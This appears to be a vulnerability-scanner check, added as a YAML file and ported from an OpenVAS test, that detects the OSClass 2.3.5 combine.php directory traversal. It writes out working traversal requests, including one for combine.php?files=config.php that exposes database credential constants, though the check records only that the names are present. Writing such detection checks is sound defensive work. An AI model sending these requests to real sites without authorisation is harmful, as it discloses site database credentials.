@@ -1,0 +1,135 @@
+# OSClass 2.3.5 and earlier — combine.php directory traversal that discloses config.php
+#
+# The combine.php script of the "modern" theme of OSClass concatenates the files named in its type and files parameters
+# without confining them to the theme directory. A ./../ prefix in type makes it read /oc-content/themes/modern/../../../
+# files, and /combine.php?files=config.php returns the application configuration (the DB_USER / DB_PASSWORD constants).
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of the web root and /osclass:
+#   1. Gate: {dir}/index.php answers 200 and identifies OSClass (footer text or generator meta tag).
+#   2. GET {dir}/oc-content/themes/modern/combine.php?type=./../../../combine.php&files=combine.php (sent verbatim over a
+#      raw socket, an HTTP client would normalise the ../) must answer 200 and return PHP source ("<?php").
+#   3. GET {dir}/combine.php?files=config.php must answer with the DB_USER or DB_PASSWORD constant names, while the same
+#      request for a random file name must not (control; an unanswered control withholds the finding). Only the presence of
+#      the constant names is recorded, never the values of the configuration.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_osclass_52336.nasl (GPL-2.0-only).
+# Improvement over the NVT: the random-file control, so a server that returns the same text for any name is discarded.
+uid: db85c73f-b0bd-4842-844f-1f8c1c18d8d2
+name: "OSClass combine.php directory traversal configuration disclosure"
+description: |
+  Detects the directory traversal in the combine.php script of the modern theme of OSClass 2.3.5 and earlier.
+
+  For the web root and the /osclass directory, the test checks that the site is OSClass, requests the theme's
+  combine.php with a ./../ path in the type parameter and expects PHP source in a 200 reply, then requests
+  combine.php?files=config.php. The finding is reported when that reply carries the DB_USER or DB_PASSWORD
+  constant names and a request for a random file name does not. Only the presence of the constant names is
+  recorded, none of the configuration values.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [osclass, directory-traversal, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/52336"
+  - "OpenVAS/Greenbone NASL 2012/gb_osclass_52336.nasl (GPL-2.0-only)"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ w: "noctis" + rand_hex(8) }
+    store_as: g
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/osclass"]
+
+  - id: init-trav
+    action: set_var
+    var_name: trav
+    var_value: {connected: false, banner: ""}
+
+  - id: init-cfg
+    action: set_var
+    var_name: cfg
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false, ready: false}
+
+  - id: gate-index
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: gate-check
+    action: script
+    store_as: res
+    code: |
+      let b = if type_of(gate.body) == "string" { gate.body } else { "" };
+      #{ ok: false, ready: gate.status == 200 && (ereg("This website is proudly using the.*OSClass", b) || stridx(b, "generator\" content=\"OSClass") >= 0) }
+
+  - id: traversal
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "res.ready"
+    send: "GET {{dir}}/oc-content/themes/modern/combine.php?type=./../../../combine.php&files=combine.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: trav
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'res.ready && trav.connected && type_of(trav.banner) == "string" && ereg("^HTTP/1\\.[01] 200", trav.banner) && stridx(trav.banner, "<?php") >= 0'
+    send: "GET {{dir}}/combine.php?files={{g.w}}.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: read-config
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'res.ready && ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    send: "GET {{dir}}/combine.php?files=config.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: cfg
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'res.ready && ctl.connected && type_of(ctl.banner) == "string" && ctl.banner != ""'
+    code: |
+      let body = |r| { if type_of(r.banner) == "string" { r.banner } else { "" } };
+      let hit = |r| { stridx(body.call(r), "DB_USER") >= 0 || stridx(body.call(r), "DB_PASSWORD") >= 0 };
+      let t = body.call(trav);
+      #{ ok: ereg("^HTTP/1\\.[01] 200", t) && stridx(t, "<?php") >= 0 && hit.call(cfg) && !hit.call(ctl), ready: true }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "OSClass combine.php directory traversal configuration disclosure"
+        description: "The modern theme's combine.php of this OSClass site read files outside the theme directory through a ./../ path, and {{dir}}/combine.php?files=config.php returned the configuration constants (DB_USER / DB_PASSWORD), while a random file name did not: the database settings of the site can be disclosed."
+        remediation: "Upgrade OSClass to a release later than 2.3.5, or remove the combine.php scripts from the themes."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/oc-content/themes/modern/combine.php?type=./../../../combine.php on port {{port}} returned PHP source, and {{dir}}/combine.php?files=config.php returned the DB_USER / DB_PASSWORD constant names; a random file name did not"
+      stop: true
